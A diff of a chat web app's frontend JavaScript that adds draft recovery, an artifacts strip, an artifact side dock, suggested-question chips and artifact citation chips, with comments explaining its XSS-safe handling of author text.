+      // Deferred until the module has finished evaluating: autosizing reaches
+      // `let`s declared further down (the scroll bookkeeping), and touching
+      // one this early throws from the temporal dead zone and kills the page.
+      queueMicrotask(autosizeComposer);
     }
     // The chips are rebuilt once `ChatAttachments` exists — it is defined
     // further down this module, after this boot-time block has run.
     _recoveredDraftAttachments = _draft.attachments;
+    // ...and the artifact chips once the picker strip is bound (same reason).
+    _recoveredDraftArtifacts = _draft.artifacts;
+  }
+}
+// TEAG-205: then the ordinary draft — what the composer held when this tab
+// last left the page. After the sign-in recovery above, and never instead of
+// it: when that refilled the box, a draft it does not already hold is the
+// question typed while the refused send was waiting, so it is appended the way
+// the stash joins its own parts (its deferred autosize, queued above, then
+// mirrors both). Into an empty composer, not under a `/chat?q=…` link:
+// following an "Ask Agnes" link is a new question, and the prefill further
+// down fills only an empty composer.
+{
+  const _draftTa = $("chat-input");
+  const _savedDraft = _readComposerDraft();
+  const _linkedQuestion = new URLSearchParams(window.location.search).get("q");
+  if (_draftTa && _savedDraft && _draftTa.value) {
+    if (!_draftTa.value.includes(_savedDraft.trim())) _draftTa.value += `\n\n${_savedDraft}`;
+  } else if (_draftTa && _savedDraft && !_linkedQuestion) {
+    _draftTa.value = _savedDraft;
+    queueMicrotask(autosizeComposer); // deferred for the reason given just above
   }
 }
 
@@ -314,6 +892,14 @@ function _maybeOpenInitialSession() {
   });
 }
 
+/** Whether the open conversation is about an artifact (`artifact-discuss` /
+ *  `artifact-companion`) — the session row projects `artifact_chat` for those
+ *  profiles only. */
+function _isArtifactConversation() {
+  const meta = currentChatId ? _sessionsCache.find(s => s.id === currentChatId) : null;
+  return Boolean(meta && meta.artifact_chat);
+}
+
 /** Re-read the open conversation's title/agent from the sidebar cache.
  *
  *  The early deep-link restore runs BEFORE `loadSidebar()` resolves, so it has
@@ -324,12 +910,20 @@ function _resyncOpenSessionMeta() {
   if (!currentChatId) return;
   const meta = _sessionsCache.find(s => s.id === currentChatId);
   if (!meta) return;
-  // The early deep-link restore had no row to read the subject from either.
+  // The early deep-link restore had no row to read the subject from either
+  // — nor the Editor's suggested questions (issue #2983) an empty Discuss
+  // conversation offers as chips under it; both come from this same row.
   _syncSubjectLine(meta.subject);
-  if (meta.agent_id && !_currentAgentId) {
-    _currentAgentId = meta.agent_id;
-    _syncAgentIdentity();
-  }
+  _syncArtifactStarterChips(meta);
+  if (meta.agent_id && !_currentAgentId) _currentAgentId = meta.agent_id;
+  // Always: the header's agent badge reads this row, which an early deep-link
+  // restore did not have yet — so a plain-chat conversation, or one whose
+  // agent id was already known, kept an empty badge until the next open.
+  _syncAgentIdentity();
+  // …and the composer's invitation, which reads the same row: a scheduled
+  // run's conversation opened from a link says "Reply to …", not the
+  // new-chat prompt the early restore fell back to (Devin Review on #3066).
+  if (_sessionHasTurns) _syncComposerForRun(meta);
   if (meta.title && _sessionHasTurns) setThreadTitle(meta.title);
 }
 
@@ -886,6 +1480,8 @@ function setThreadTitle(title) {
  *  untrusted author text and this is the last place it passes through. */
 const SUBJECT_TITLE_MAX = 120;
 
+const ARTIFACT_BOUND_AGENT_LABEL = "About this artifact";
+
 /** The "Discussing: <title> (vN)" line above a conversation that is ABOUT
  *  something — today an `artifact-discuss` session opened from an artifact
  *  reader's "Discuss in Agnes". `subject` is the `{kind, title, version, url}`
@@ -896,12 +1492,22 @@ const SUBJECT_TITLE_MAX = 120;
  *  The title is untrusted author text: textContent only, never innerHTML.
  *  The link takes only an http(s) URL, set via `href`. */
 function _syncSubjectLine(subject) {
+  _syncArtifactDock(subject);
+  _syncAgentSelect();
+  _syncAgentIdentity();
   const line = $("chat-subject");
   const link = $("chat-subject-link");
   const version = $("chat-subject-version");
   if (!line || !link || !version) return;
+  // The fold-request note rides on this line and is pinned per session.
+  _syncFoldCommentNote();
   if (!subject || subject.kind !== "artifact" || typeof subject.title !== "string") {
     line.hidden = true;
+    // No subject, no starter chips (issue #2983): every reset path — a
+    // failed create, an inaccessible restore, an archive — comes through
+    // here with `null`, and a chip left behind would prefill an artifact
+    // question into a conversation that is no longer about it.
+    _syncArtifactStarterChips(null);
     return;
   }
   let title = subject.title.trim() || "Untitled artifact";
@@ -910,23 +1516,576 @@ function _syncSubjectLine(subject) {
   const url = typeof subject.url === "string" && /^https?:\/\//.test(subject.url) ? subject.url : "";
   if (url) link.href = url;
   else link.removeAttribute("href");
-  version.textContent = Number.isInteger(subject.version) ? `(v${subject.version})` : "";
+  version.textContent = Number.isInteger(subject.version) ? `\u00b7 v${subject.version}` : "";
   line.hidden = false;
 }
 
-//: The first question a Discuss conversation is pre-filled with.
-const ARTIFACT_STARTER_PROMPT = "Summarize this artifact and its key numbers.";
+// ---------- Artifacts strip -----------------------------------------------
+// "Artifacts in this conversation" (#2983): every artifact the conversation
+// touched, once, with what happened to it. The "Discussing" line above names
+// only the artifact the chat was STARTED from; a session that read one
+// dashboard and commented on a second document showed nothing about the
+// second. The list is the SERVER's, derived from the session's own
+// successful artifact tool calls (app/chat/artifact_sources.py) — it rides
+// the `assistant_message` frame as `artifacts` and the last assistant row of
+// GET /sessions/{id}/messages, so a live turn and a reload draw the same
+// strip. Never from the model's text.
+//
+// Every title is author-written: textContent only. Every link is the
+// server-built reader URL, http(s) or nothing.
 
-/** Pre-fill — never send — the composer of a conversation opened by
- *  `/chat?artifact=`, and focus it. A GET never sends a message on the
- *  reader's behalf; the reader decides. A composer already holding text (a
- *  recovered draft) is left alone. */
-function _prefillArtifactStarter() {
+//: How many rows show before the rest fold behind "N artifacts".
+const _ARTIFACTS_VISIBLE = 2;
+
+//: Reader-facing copy per role. Keys are the server's vocabulary
+//: (`_ROLE_ORDER` in app/chat/artifact_sources.py); tests pin the two.
+const _ARTIFACT_ROLE = {
+  discussed: "discussed",
+  "new version": "new version",
+  commented: "commented",
+  read: "read",
+};
+
+function _artifactRow(item) {
+  const row = document.createElement("span");
+  row.className = "cloud-chat-artifact";
+  const href = _artifactHref(item.url);
+  const link = document.createElement(href ? "a" : "span");
+  link.className = "cloud-chat-artifact-title";
+  if (href) {
+    link.href = href;
+    link.target = "_blank";
+    link.rel = "noopener";
+  }
+  let title = typeof item.title === "string" ? item.title.trim() : "";
+  if (!title) title = "Untitled artifact";
+  if (title.length > SUBJECT_TITLE_MAX) title = title.slice(0, SUBJECT_TITLE_MAX - 1) + "\u2026";
+  link.textContent = title;
+  row.appendChild(link);
+  if (Number.isInteger(item.version)) {
+    const v = document.createElement("span");
+    v.className = "cloud-chat-artifact-version";
+    v.textContent = `v${item.version}`;
+    row.appendChild(v);
+  }
+  for (const role of Array.isArray(item.roles) ? item.roles : []) {
+    if (!Object.prototype.hasOwnProperty.call(_ARTIFACT_ROLE, role)) continue;
+    const commentHref = role === "commented" ? _artifactHref(item.comment_url) : "";
+    const badge = document.createElement(commentHref ? "a" : "span");
+    badge.className = `cloud-chat-artifact-role is-role-${role.replace(/\s+/g, "-")}`;
+    if (commentHref) {
+      badge.href = commentHref;
+      badge.target = "_blank";
+      badge.rel = "noopener";
+    }
+    let text = _ARTIFACT_ROLE[role];
+    if (role === "new version" && Number.isInteger(item.new_version)) text = `new version v${item.new_version}`;
+    badge.textContent = text;
+    row.appendChild(badge);
+  }
+  const dockBtn = _showBesideChatButton(item, "cloud-chat-artifact-dock-btn");
+  if (dockBtn) row.appendChild(dockBtn);
+  return row;
+}
+
+let _lastArtifactsStrip = null;
+
+/** Draw (or hide) the strip. `items` is the server's list — `null`/empty
+ *  hides it, which is also how a conversation that never touched an
+ *  artifact, or a freshly opened one, looks. */
+function _syncArtifactsStrip(items) {
+  _lastArtifactsStrip = items;
+  const strip = $("chat-artifacts");
+  const list = $("chat-artifacts-list");
+  const more = $("chat-artifacts-more");
+  if (!strip || !list || !more) return;
+  const rows = Array.isArray(items) ? items.filter((it) => it && typeof it === "object") : [];
+  if (!rows.length) {
+    strip.hidden = true;
+    list.replaceChildren();
+    more.hidden = true;
+    return;
+  }
+  const nodes = rows.map(_artifactRow);
+  const paint = (expanded) => list.replaceChildren(...(expanded ? nodes : nodes.slice(0, _ARTIFACTS_VISIBLE)));
+  if (nodes.length <= _ARTIFACTS_VISIBLE) {
+    paint(true);
+    more.hidden = true;
+  } else {
+    // Collapsed past two: the strip is a header line, not a panel. The
+    // toggle carries the count so the folded rows are still announced.
+    let expanded = false;
+    paint(false);
+    more.hidden = false;
+    more.textContent = `${nodes.length} artifacts`;
+    more.setAttribute("aria-expanded", "false");
+    more.onclick = () => {
+      expanded = !expanded;
+      paint(expanded);
+      more.setAttribute("aria-expanded", expanded ? "true" : "false");
+      more.textContent = expanded ? "Show fewer" : `${nodes.length} artifacts`;
+    };
+  }
+  strip.hidden = false;
+}
+
+/** The strip's state as of a history payload: the LAST assistant row that
+ *  carries the server's list (only the conversation's last one does). */
+function _artifactsFromHistory(history) {
+  for (let i = history.length - 1; i >= 0; i--) {
+    const m = history[i];
+    if (m && m.role === "assistant" && Array.isArray(m.artifacts)) return m.artifacts;
+  }
+  return [];
+}
+// ---------- end artifacts strip ------------------------------------------
+
+const _artifactReaderOrigin = document.body ? document.body.dataset.artifactReaderOrigin || "" : "";
+const _artifactDock = window.ArtifactDock && window.ArtifactSelectionPanel && $("chat-artifact-dock")
+  ? window.ArtifactDock.create({
+      frame: $("chat-artifact-dock-frame"),
+      status: $("chat-artifact-dock-status"),
+      title: $("chat-artifact-dock-title"),
+      modeBox: $("chat-artifact-dock-mode"),
+      chip: {
+        box: $("chat-artifact-selection"),
+        label: $("chat-artifact-selection-label"),
+        text: $("chat-artifact-selection-text"),
+        more: $("chat-artifact-selection-more"),
+        full: $("chat-artifact-selection-full"),
+        images: $("chat-artifact-selection-images"),
+        clear: $("chat-artifact-selection-clear"),
+      },
+      readerOrigin: _artifactReaderOrigin,
+      brand: _brandName(),
+    })
+  : null;
+let _dockChatId = null;
+let _dockDismissed = false;
+
+function _boundDiscussMeta() {
+  const meta = currentChatId ? _sessionsCache.find(s => s.id === currentChatId) : null;
+  if (!meta || !meta.artifact_chat || meta.artifact_chat.bound !== true) return null;
+  if (meta.profile_context && meta.profile_context.version !== undefined) return null;
+  return meta;
+}
+
+function _artifactDockAvailable() {
+  return !!(_artifactDock && _artifactReaderOrigin && _boundDiscussMeta());
+}
+
+function _setArtifactDockOpen(open) {
+  const aside = $("chat-artifact-dock");
+  if (!aside) return;
+  aside.hidden = !open;
+  document.body.classList.toggle("chat-artifact-dock-open", !!open);
+  const reopen = $("chat-subject-dock");
+  if (reopen) reopen.hidden = open || !_artifactDockAvailable();
+}
+
+function _showBesideChat(item) {
+  if (!_artifactDockAvailable()) return;
+  const target = window.ArtifactDock.targetFrom(item);
+  if (!target) {
+    showToast("This artifact cannot be shown beside the chat.", "warn");
+    return;
+  }
+  _dockDismissed = false;
+  _setArtifactDockOpen(true);
+  _artifactDock.show(target);
+}
+
+function _syncNewArtifactConversationButton(subject) {
+  const btn = $("chat-subject-new");
+  if (!btn) return;
+  btn.hidden = !(subject && subject.kind === "artifact" && _boundDiscussMeta() && window.ArtifactDock
+    && window.ArtifactDock.targetFrom(subject));
+}
+
+function _legacyCompanionMeta() {
+  const meta = currentChatId ? _sessionsCache.find(s => s.id === currentChatId) : null;
+  if (!meta || !meta.artifact_chat || meta.artifact_chat.bound !== true) return null;
+  return meta.profile_context && meta.profile_context.version !== undefined ? meta : null;
+}
+
+function _syncLegacyCompanionButton() {
+  const legacy = !_legacyCompanionMeta();
+  const btn = $("chat-subject-legacy");
+  if (btn) btn.hidden = legacy;
+  const line = $("chat-legacy-companion");
+  if (line) line.hidden = legacy;
+}
+
+function _errorCode(err) {
+  if (!err) return "";
+  if (err.code) return String(err.code);
+  const d = err.detail;
+  return d && typeof d === "object" && typeof d.error === "string" ? d.error : "";
+}
+
+function _continueLegacyCompanionInNewChat() {
+  const meta = _legacyCompanionMeta();
+  const btn = $("chat-subject-legacy");
+  if (!meta || (btn && btn.disabled)) return;
+  if (btn) btn.disabled = true;
+  api(`/api/chat/sessions/${encodeURIComponent(meta.id)}/open-in-full-chat`, { method: "POST" })
+    .then((res) => {
+      const url = res && typeof res.url === "string" ? res.url : "";
+      if (url.indexOf("/chat?session=") !== 0) throw new Error("open_in_full_chat_failed");
+      window.location.href = url;
+    })
+    .catch((err) => {
+      if (btn) btn.disabled = false;
+      if (handleExpiredSession(err)) return;
+      const busy = _errorCode(err) === "companion_busy";
+      showToast(
+        busy
+          ? "An answer is still being written. Try again once it has finished."
+          : "This conversation could not be continued in a new chat.",
+        "error",
+      );
+    });
+}
+
+let _newBoundConversationPending = null;
+
+function _startNewBoundArtifactConversation() {
+  if (_newBoundConversationPending) return _newBoundConversationPending;
+  const meta = _boundDiscussMeta();
+  const target = meta && meta.subject && window.ArtifactDock ? window.ArtifactDock.targetFrom(meta.subject) : null;
+  if (!target) return null;
+  const btn = $("chat-subject-new");
+  if (btn) btn.disabled = true;
+  _newBoundConversationPending = Promise.resolve()
+    .then(() => newChat(null, target.ref, { ask: true }))
+    .catch((err) => {
+      if (!handleExpiredSession(err)) showToast(_artifactStartMessage(err), "error");
+    })
+    .finally(() => {
+      _newBoundConversationPending = null;
+      if (btn) btn.disabled = false;
+    });
+  return _newBoundConversationPending;
+}
+
+function _syncArtifactDock(subject) {
+  _syncNewArtifactConversationButton(subject);
+  _syncLegacyCompanionButton();
+  if (!_artifactDock) return;
+  const bound = _artifactDockAvailable() && subject && subject.kind === "artifact";
+  if (!bound && !subject && _artifactDockAvailable() && _dockChatId === currentChatId) {
+    _setArtifactDockOpen(!_dockDismissed);
+    return;
+  }
+  if (!bound) {
+    if (_dockChatId !== null || !$("chat-artifact-dock").hidden) {
+      _dockChatId = null;
+      _dockDismissed = false;
+      _artifactDock.hide();
+      _setArtifactDockOpen(false);
+    }
+    return;
+  }
+  if (_dockChatId === currentChatId) {
+    _setArtifactDockOpen(!_dockDismissed);
+    return;
+  }
+  _dockChatId = currentChatId;
+  _dockDismissed = false;
+  const target = window.ArtifactDock.targetFrom(subject);
+  _setArtifactDockOpen(true);
+  _artifactDock.show(target);
+  _syncArtifactsStrip(_lastArtifactsStrip);
+}
+
+function _showBesideChatButton(item, cls) {
+  if (!_artifactDockAvailable() || !window.ArtifactDock.targetFrom(item)) return null;
+  const btn = document.createElement("button");
+  btn.type = "button";
+  btn.className = cls;
+  btn.textContent = "Show beside chat";
+  btn.addEventListener("click", () => _showBesideChat(item));
+  return btn;
+}
+
+function _takeDockSelection() {
+  if (!_artifactDock || !_boundDiscussMeta()) return null;
+  return _artifactDock.take();
+}
+
+function _restoreDockSelection(entry) {
+  if (!_artifactDock || !entry) return false;
+  return _artifactDock.restore(entry);
+}
+
+function _canRestoreDockSelection(entry) {
+  return !!(_artifactDock && entry && _artifactDock.canRestore(entry));
+}
+
+function _renderArtifactChatClosed(reason) {
+  const meta = _boundDiscussMeta();
+  const subject = meta && meta.subject;
+  const target = subject ? window.ArtifactDock.targetFrom(subject) : null;
+  if (_artifactDock) _artifactDock.clear();
+  renderSystemNote(window.ArtifactDock.refusalCopy(reason, subject && subject.title), "error", {
+    action: {
+      label: "Start a new conversation",
+      onClick: () => {
+        const start = target ? newChat(null, target.ref, { ask: true }) : newChat();
+        Promise.resolve(start).catch((err) => {
+          if (!handleExpiredSession(err)) showToast(_artifactStartMessage(err), "error");
+        });
+      },
+    },
+  });
+}
+
+async function _adoptOrCreateBoundArtifactChat(ref, { fresh = false, version = null } = {}) {
+  let rows = [];
+  if (!fresh) {
+    try {
+      rows = await api(`/api/chat/sessions?profile=artifact-discuss&subject=${encodeURIComponent(ref)}`);
+    } catch (err) {
+      if (err && err.status === 401) throw err;
+      rows = [];
+    }
+  }
+  const row = Array.isArray(rows) ? rows.find(r => r && r.id && r.artifact_chat && r.artifact_chat.bound === true) : null;
+  let result;
+  if (row && !row.artifact_chat.refused) {
+    if (!_sessionsCache.some(s => s.id === row.id)) _sessionsCache.unshift(row);
+    await openSession(row.id);
+    result = { sessionId: row.id, created: false };
+  } else {
+    let sessionId;
+    try {
+      sessionId = await newChat(null, ref, { ask: true });
+    } catch (err) {
+      if (!err || err.status !== 501) throw err;
+      return { sessionId: await newChat(null, ref), created: true };
+    }
+    result = { sessionId, created: true };
+  }
+  _dockRequestedVersion(version, result.sessionId);
+  return result;
+}
+
+function _dockRequestedVersion(version, sessionId) {
+  if (!Number.isInteger(version) || version < 1) return;
+  if (!sessionId || currentChatId !== sessionId) return;
+  const meta = _boundDiscussMeta();
+  if (!meta || !meta.subject || meta.subject.kind !== "artifact") return;
+  _showBesideChat(Object.assign({}, meta.subject, { version }));
+}
+
+{
+  const newBtn = $("chat-subject-new");
+  if (newBtn) newBtn.addEventListener("click", _startNewBoundArtifactConversation);
+  const legacyBtn = $("chat-subject-legacy");
+  if (legacyBtn) legacyBtn.addEventListener("click", _continueLegacyCompanionInNewChat);
+}
+
+if (_artifactDock) {
+  const closeBtn = $("chat-artifact-dock-close");
+  if (closeBtn) {
+    closeBtn.addEventListener("click", () => {
+      _dockDismissed = true;
+      _artifactDock.clear();
+      _setArtifactDockOpen(false);
+    });
+  }
+  const reopen = $("chat-subject-dock");
+  if (reopen) {
+    reopen.addEventListener("click", () => {
+      const meta = _boundDiscussMeta();
+      const current = _artifactDock.target();
+      if (current) {
+        _dockDismissed = false;
+        _setArtifactDockOpen(true);
+      } else if (meta && meta.subject) {
+        _showBesideChat(meta.subject);
+      }
+    });
+  }
+}
+
+//: The first question a Discuss conversation is pre-filled with — when the
+//: artifact's Editor wrote no suggested questions of their own.
+const ARTIFACT_STARTER_PROMPT = "Summarize this artifact and its key numbers.";
+//: The composer's input generation (`_composerInputGen`, declared with the
+//: composer state below) the generic starter was inserted at, null when it was not
+//: (or was already replaced). Chips arriving later replace the starter only
+//: while this still equals `_composerInputGen`.
+let _starterPrefillGen = null;
+
+/** Whether the open conversation's cached row already says the Editor wrote
+ *  suggested questions — in which case the chips are on their way with the
+ *  history fetch and the generic starter must not be inserted at all. */
+function _sessionCarriesSuggestedQuestions() {
+  const meta = _sessionsCache.find(s => s.id === currentChatId);
+  const questions = meta && meta.subject && meta.subject.kind === "artifact" ? meta.subject.suggested_questions : null;
+  return Array.isArray(questions) && questions.length > 0;
+}
+
+/** The Editor's suggested questions (issue #2983) as chips under the
+ *  "Discussing" line, from the session's `subject.suggested_questions`,
+ *  for a conversation that has not started. "Started" is `_sessionHasTurns`
+ *  — what the history fetch proved — never the title: a session can be
+ *  renamed while it is still empty (rename_session), and a renamed empty
+ *  discussion keeps its chips. Rendered by the shared
+ *  js/suggested_questions.js component (textContent only — author text).
+ *  A click PREFILLS the composer (`fillComposer`: the reader sees and edits
+ *  the question before it costs a turn, and presses Send) — never sends.
+ *  The chips stay, so another can be picked, until the conversation has a
+ *  turn (`_markConversationStarted`) or the subject is reset
+ *  (`_syncSubjectLine(null)` — a failed create, an inaccessible restore, a
+ *  session archived or switched), so a click can never put an artifact
+ *  question into a context-less chat. Returns how many chips are showing,
+ *  0 when none. */
+function _syncArtifactStarterChips(meta) {
+  const box = $("chat-artifact-questions");
+  const chips = window.suggestedQuestionChips;
+  if (!box || !chips) return 0;
+  const subject = meta && meta.subject;
+  const questions = subject && subject.kind === "artifact" ? subject.suggested_questions : null;
+  // Only once THIS conversation's history has loaded and shown no turns:
+  // the sidebar can resolve before the history fetch, and `_sessionHasTurns`
+  // is false until that fetch says otherwise, so an earlier draw would show
+  // chips for a conversation that turns out to have messages.
+  if (!Array.isArray(questions) || !questions.length || _sessionHasTurns || _historyLoadedFor !== currentChatId) {
+    chips.clear(box);
+    return 0;
+  }
+  const n = chips.render(box, questions, (text) => {
+    fillComposer(text);
+    // Not a dashboard suggestion chip: a seed one of those left behind must
+    // not be recorded as accepted when this question is sent.
+    _composerSeed = null;
+  });
+  // The chips replace the generic starter: `newChat` resolves after the
+  // sidebar fetch, not after the history fetch that draws these, so on a
+  // slow history the deep link may already have put the fixed first question
+  // in the composer. Cleared only while it is exactly that text and the
+  // reader has not typed since it went in — an edit is theirs to keep.
+  const ta = $("chat-input");
+  if (n && ta && ta.value === ARTIFACT_STARTER_PROMPT && _starterPrefillGen !== null && _starterPrefillGen === _composerInputGen) {
+    _setComposerText(ta, "");
+    autosizeComposer();
+  }
+  _starterPrefillGen = null;
+  return n;
+}
+
+function _artifactStarterChipsShown() {
+  const box = $("chat-artifact-questions");
+  return !!box && !box.hidden;
+}
+
+/** Pre-fill — never send — the composer of the conversation `sessionId`
+ *  opened by `/chat?artifact=`, and focus it. A GET never sends a message on
+ *  the reader's behalf; the reader decides. A composer already holding text
+ *  (a recovered draft) is left alone.
+ *
+ *  `sessionId` is the session `newChat` created — captured before its first
+ *  await, and what it resolves with. `newChat` goes on to await the agent
+ *  list and a sidebar refresh AFTER the session is open, and the reader can
+ *  click another conversation meanwhile; reading `currentChatId` here would
+ *  then name THAT one, and the starter (and the request below) would land
+ *  in a conversation about something else. If the created session is no
+ *  longer current, nothing is touched.
+ *
+ *  With `&comment=<thread id>` (the detail page's "Incorporate into a new
+ *  version" on an open comment, #2983) the prefill is that request instead,
+ *  built by chat_fold_comment.js from the comment it fetches as the current
+ *  user — the URL never carries the text. The starter goes in first so the
+ *  page is never blank while the comment loads; the request replaces it
+ *  only if the person has not typed meanwhile — counted from the moment the
+ *  starter went in (`_composerInputGen`), because the text alone cannot
+ *  tell an untouched starter from a draft edited and undone back to the
+ *  same words. A comment that cannot be read yields no request, and the
+ *  starter simply stays. */
+function _prefillArtifactStarter(artifactRef, commentId, sessionId, inputGenAtStart) {
+  if (!sessionId || currentChatId !== sessionId) return;
+  // `newChat` awaited the agent list and a sidebar refresh with the
+  // composer live: a conversation that already has a turn, a send in
+  // flight, or a composer touched since `newChat` started (its input
+  // generation moved past `inputGenAtStart`, captured before the call) is
+  // the person's — nothing is pre-filled over it.
+  if (_sessionHasTurns || _turnInFlight) return;
+  if (Number.isInteger(inputGenAtStart) && _composerInputGen !== inputGenAtStart) return;
   const ta = $("chat-input");
   if (!ta || ta.value.trim()) return;
+  // The Editor's suggested questions (issue #2983) stand in for the generic
+  // starter: none is inserted when their chips are showing or the created
+  // row already carries questions (the chips come with the history fetch,
+  // which may be after `newChat` resolved). A fold request is the person's
+  // explicit ask and is pre-filled regardless — the chips then leave it be.
+  if (!commentId && (_artifactStarterChipsShown() || _sessionCarriesSuggestedQuestions())) return;
   _setComposerText(ta, ARTIFACT_STARTER_PROMPT);
+  _starterPrefillGen = commentId ? null : _composerInputGen;
   autosizeComposer();
   ta.focus();
+  if (!commentId) return;
+  const untouched = _composerInputGen;
+  loadFoldCommentPrefill(artifactRef, commentId).then((fold) => {
+    // Still the conversation the request was asked for, still untouched,
+    // still not under way.
+    if (!fold || currentChatId !== sessionId) return;
+    if (_sessionHasTurns || _turnInFlight) return;
+    if (_composerInputGen !== untouched) return;
+    if (ta.value.trim() !== ARTIFACT_STARTER_PROMPT) return;
+    _setComposerText(ta, fold.text);
+    autosizeComposer();
+    ta.focus();
+    _setFoldCommentNote(sessionId, fold.label, fold.text);
+  });
+}
+
+//: Which comment the fold request in the composer is about — `{chatId,
+//: label, text}` — for the reader's eyes only. The label is a commenter's
+//: text: it is shown as a text-only note in the "Discussing:" line and is
+//: never part of the request itself (chat_fold_comment.js explains why).
+//: `text` is the request as pre-filled: the note describes THAT text, and
+//: lives exactly as long as the composer still holds it.
+let _foldCommentNote = null;
+
+function _setFoldCommentNote(chatId, label, text) {
+  _foldCommentNote =
+    chatId && typeof label === "string" && label && typeof text === "string" && text
+      ? { chatId, label, text: text.trim(), inputGen: _composerInputGen }
+      : null;
+  _syncFoldCommentNote();
+}
+
+/** Draw the note — or drop it for good. It is kept only while the
+ *  conversation it was pinned to is still current, the person has not typed
+ *  in the composer since the request was pre-filled (`inputGen`, the
+ *  composer's input-event count when the note was set — an edit undone back
+ *  to the same words is still their text now), AND the composer holds the
+ *  pre-filled request verbatim (a programmatic replacement fires no input
+ *  event). Once the request is sent (the composer is emptied), edited,
+ *  replaced, or another conversation is opened, the note is gone and does
+ *  not come back. Called from every path that changes the composer's text
+ *  or the open session. textContent only. */
+function _syncFoldCommentNote() {
+  const note = $("chat-subject-comment");
+  const pinned = _foldCommentNote;
+  if (!pinned) {
+    if (note) note.textContent = "";
+    return;
+  }
+  const ta = $("chat-input");
+  const typed = _composerInputGen !== pinned.inputGen;
+  const holdsRequest = !!ta && ta.value.trim() === pinned.text;
+  if (pinned.chatId !== currentChatId || typed || !holdsRequest) {
+    _foldCommentNote = null;
+    if (note) note.textContent = "";
+    return;
+  }
+  if (!note) return;
+  let label = pinned.label.trim();
+  if (label.length > SUBJECT_TITLE_MAX) label = label.slice(0, SUBJECT_TITLE_MAX - 1) + "…";
+  note.textContent = `· incorporating comment “${label}”`;
 }
 
 // ---------- Mermaid diagrams ----------------------------------------------
@@ -934,8 +2093,8 @@ function _prefillArtifactStarter() {
 //
 // 1. It must NOT go through renderMarkdownSafe. Mermaid's output carries a
 //    <style> block that every one of its class-based colours depends on, and
-//    `style` is in _DANGEROUS_TAGS — sanitizing mermaid's SVG would strip its
-//    appearance and leave a grey skeleton. So the fence survives sanitization
+//    `style` is in _DANGEROUS_TAGS (markdown_safe.js) — sanitizing mermaid's
+//    SVG would strip its appearance and leave a grey skeleton. So the fence survives sanitization
 //    as an ordinary code block (inert text), and only afterwards do we hand
 //    the SOURCE to mermaid and insert what it returns. The untrusted thing is
 //    the diagram source; `securityLevel: 'strict'` is mermaid's own answer to
@@ -1557,6 +2716,7 @@ const _CLAIM_LABEL = {
   metric: "metric",
   glossary: "glossary",
   document: "document",
+  artifact: "artifact",
   assumption: "assumes",
 };
 
@@ -1656,7 +2816,87 @@ function _claimHref(claim) {
   if (claim.kind === "metric") return `/semantic-layer?tab=all_metrics&q=${encodeURIComponent(ref)}`;
   if (claim.kind === "glossary") return `/semantic-layer?tab=all_glossary&q=${encodeURIComponent(ref)}`;
   if (claim.kind === "document" && claim.url) return claim.url;
+  // An `artifact` claim is SERVER-DERIVED (app/chat/artifact_sources.py):
+  // its `url` is the reader-host link built from the share id, never from
+  // anything the model wrote — an absolute http(s) URL, or nothing.
+  if (claim.kind === "artifact") return _artifactHref(claim.url);
   return "";
+}
+
+/** A reader-host link the server built, or "" — the same http(s) rule the
+ *  "Discussing" line applies before it sets an href. */
+function _artifactHref(url) {
+  return typeof url === "string" && /^https?:\/\//.test(url) ? url : "";
+}
+
+/** What an artifact chip is CALLED: its title (author text, set as a text
+ *  node, never markup), falling back to the id when the server had none. */
+function _artifactName(claim) {
+  const title = typeof claim.title === "string" ? claim.title.trim() : "";
+  return title || claim.ref || "Untitled artifact";
+}
+
+/** The chip's face for one claim. Every kind but `artifact` IS its ref — a
+ *  registry id, a `family/name`, a filename. An artifact's ref is an opaque
+ *  id nobody recognises (the defect in #2983), so the face is the title,
+ *  with the version read and — for a live-data query — the query's name
+ *  and when its rows were computed, as muted metadata after it. */
+function _appendClaimFace(chip, c) {
+  if (c.kind !== "artifact") {
+    chip.appendChild(document.createTextNode(c.ref));
+    return;
+  }
+  chip.appendChild(document.createTextNode(_artifactName(c)));
+  const bits = [];
+  if (Number.isInteger(c.version)) bits.push(`v${c.version}`);
+  if (typeof c.query === "string" && c.query) bits.push(c.query);
+  if (typeof c.refreshed_at === "string" && c.refreshed_at) bits.push(`data as of ${_asOf(c.refreshed_at)}`);
+  if (!bits.length) return;
+  const meta = document.createElement("span");
+  meta.className = "msg-source-meta";
+  meta.textContent = bits.join(" · ");
+  chip.appendChild(meta);
+}
+
+/** An ISO timestamp as the reader's local date and time; the raw string
+ *  when it does not parse (the server hands over whatever the snapshot
+ *  recorded, and a chip must never go blank over a format). */
+function _asOf(iso) {
+  const d = new Date(iso);
+  if (Number.isNaN(d.getTime())) return iso;
+  return d.toLocaleString(undefined, { dateStyle: "medium", timeStyle: "short" });
+}
+
+/** The safety net for the answer TEXT (#2983): a model that cites an
+ *  artifact by its bare id in inline code — `PuPZvpKxgXUJ6EZCa7TnM3O5` —
+ *  gets that code span replaced with a link carrying the title, but ONLY
+ *  for an id (or share id) that is one of THIS turn's own artifact sources,
+ *  which the server derived from the tool calls that actually ran. No
+ *  guessing: an id the turn did not read stays exactly as written, and a
+ *  code block (`pre > code`) is never touched. The title is a text node. */
+function _linkArtifactIds(bubble, claims) {
+  const body = bubble && bubble.querySelector(".msg-body");
+  if (!body || !claims.length) return;
+  const byId = new Map();
+  for (const c of claims) {
+    const href = _artifactHref(c.url);
+    if (!href) continue;
+    if (c.ref) byId.set(c.ref, c);
+    if (typeof c.share_id === "string" && c.share_id) byId.set(c.share_id, c);
+  }
+  if (!byId.size) return;
+  for (const code of body.querySelectorAll("code")) {
+    if (code.closest("pre, a, .tool-block")) continue;
+    const claim = byId.get((code.textContent || "").trim());
+    if (!claim) continue;
+    const a = document.createElement("a");
+    a.className = "msg-artifact-ref";
+    a.href = _artifactHref(claim.url);
+    a.target = "_blank";
+    a.rel = "noopener";
+    a.textContent = _artifactName(claim);
+    code.replaceWith(a);
+  }
 }
 
 /** Chips under an assistant turn. `verdict` is the server's, never recomputed
@@ -1694,7 +2934,7 @@ function _bubbleHasFigure(bubble) {
 //: `VERIFIABLE_KINDS` by tests/test_chat_sources_ui.py. `assumption` has
 //: none on purpose — it is not a reference, and it wears an origin badge
 //: instead (see `_renderAssumptionChip`).
-const _CLAIM_ICON = { table: "table", metric: "chart-line", glossary: "book-open", document: "file-text" };
+const _CLAIM_ICON = { table: "table", metric: "chart-line", glossary: "book-open", document: "file-text", artifact: "file" };
 
 //: How many references the row shows before the rest fold behind "+N more".
 //: Four covers the overwhelming majority of answers outright — under it there
@@ -1717,6 +2957,7 @@ const _BUBBLE_TAIL_ORDER = [
